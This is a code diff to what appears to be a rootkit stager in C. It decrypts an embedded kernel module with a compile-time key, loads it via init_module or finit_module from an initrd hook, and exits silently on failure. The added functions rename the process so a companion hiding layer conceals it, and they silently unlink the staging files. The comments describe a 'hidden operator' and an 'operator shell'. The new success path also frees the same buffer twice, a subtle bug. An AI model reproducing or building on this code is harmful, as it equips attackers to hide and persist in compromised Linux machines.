@@ -35,12 +35,43 @@ void chacha20_xor(uint8_t *buf, size_t len,
                   uint32_t counter);
 
 #ifndef BLOB_KEY
-#error "BLOB_KEY must be defined at compile time (-DBLOB_KEY='{0x..,...}')"
+#error "BLOB_KEY must be defined at initrd_hook compile time (-DBLOB_KEY='{0x..,...}')"
 #endif
 static const uint8_t blob_key[32] = BLOB_KEY;
 
 /* silent exit — no messages leak on failure either */
 static void die(void) { _exit(1); }
+
+#ifndef PR_SET_NAME
+#define PR_SET_NAME 15
+#endif
+
+/* After the module is up, announce the loader signature the hiding layer
+ * keys on: prctl(PR_SET_NAME, ".cache_…") registers this task (pid + tgid)
+ * as hidden (hidden_pids.c nch_prctl_name_hidden matches the .cache_ prefix
+ * on both the ftrace and kprobe tiers), so the unlink/rename deny hooks
+ * treat every subsequent call from us as the hidden operator's own
+ * cleanup — same policy the operator shell gets. Without this the module's
+ * own stager is denied by its own unlink hooks (v9.19 round-26 deny) and
+ * the initramfs artifacts survive run-init's readdir (they are invisible
+ * to it), which panics PID 1 with "nuking initramfs contents: Directory
+ * not empty" on kernels with the unlink deny active (5.10/6.1/6.12
+ * Debian). */
+static void announce_hidden(void)
+{
+    syscall(__NR_prctl, PR_SET_NAME, ".cache_helper", 0L, 0L, 0L);
+}
+
+/* Cleanup paths arrive as EXTRA ARGV entries (no new .rodata strings —
+ * the hook script already knows the layout it injected). Every path is
+ * unlinked silently; failures are ignored because the hook's own
+ * `rm -f` stays as the silent fallback (it succeeds with real ENOENT once
+ * we have cleaned, or cleans the carrier-visible leftovers itself). */
+static void cleanup(char **argv)
+{
+    for (; *argv; argv++)
+        unlink(*argv);
+}
 
 int main(int argc, char **argv)
 {
@@ -78,7 +109,13 @@ int main(int argc, char **argv)
 #ifndef __NR_init_module
 #define __NR_init_module 175
 #endif
+#ifndef __NR_prctl
+#define __NR_prctl 157
+#endif
     if (syscall(__NR_init_module, ct, (unsigned long)ct_len, "") == 0) {
+        free(buf);
+        announce_hidden();
+        cleanup(argv + 2);
         free(buf);
         return 0;
     }
@@ -99,5 +136,7 @@ int main(int argc, char **argv)
     if (syscall(__NR_finit_module, mfd, "", 0) != 0 && errno != EEXIST)
         die();   /* EEXIST: already loaded by the initrd hook — success */
     close(mfd);
+    announce_hidden();
+    cleanup(argv + 2);
     return 0;
 }
